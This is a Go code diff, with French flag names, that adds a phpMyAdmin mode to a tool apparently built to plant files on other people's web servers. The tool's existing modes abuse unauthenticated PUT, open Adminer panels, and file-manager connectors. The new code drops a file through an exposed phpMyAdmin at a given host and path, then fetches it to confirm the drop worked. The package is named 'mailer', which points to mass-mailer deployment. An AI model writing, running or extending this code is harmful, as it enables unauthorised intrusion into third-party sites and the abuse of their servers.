@@ -22,6 +22,7 @@ func main() {
 	cible := flag.String("cible", "", "hote a tester (defaut: premier hote de la base)")
 	casser := flag.Bool("casser-ftp", false, "pointer FTP sur un port mort pour forcer le repli SFTP")
 	put := flag.Bool("put", false, "tester uniquement le depot par PUT sur -cible, sans identifiants")
+	pmaMode := flag.Bool("pma", false, "tester le depot SQL sur un phpMyAdmin ouvert (-cible et -chemin)")
 	adminer := flag.Bool("adminer", false, "tester le depot SQL sur un Adminer ouvert (-cible et -chemin)")
 	endpoint := flag.String("endpoint", "", "connecteur a tester (elfinder, kcfinder, fckeditor) avec -cible et -chemin")
 	cheminConnecteur := flag.String("chemin", "", "chemin du connecteur pour -endpoint")
@@ -49,6 +50,22 @@ func main() {
 		if err == nil {
 			fmt.Printf("apres suppression: http=%d\n", reponse.StatusCode)
 			reponse.Body.Close()
+		}
+		return
+	}
+	if *pmaMode {
+		if *cible == "" || *cheminConnecteur == "" {
+			log.Fatal("-cible et -chemin requis avec -pma")
+		}
+		lien, err := mailer.DeployerPMApma(ctx, *cible, *cheminConnecteur)
+		fmt.Printf("depot SQL pma: %q err=%v\n", lien, err)
+		if err == nil {
+			reponse, err := http.Get(lien)
+			if err == nil {
+				corps, _ := io.ReadAll(io.LimitReader(reponse.Body, 60))
+				reponse.Body.Close()
+				fmt.Printf("verif: http=%d corps=%q\n", reponse.StatusCode, strings.TrimSpace(string(corps)))
+			}
 		}
 		return
 	}
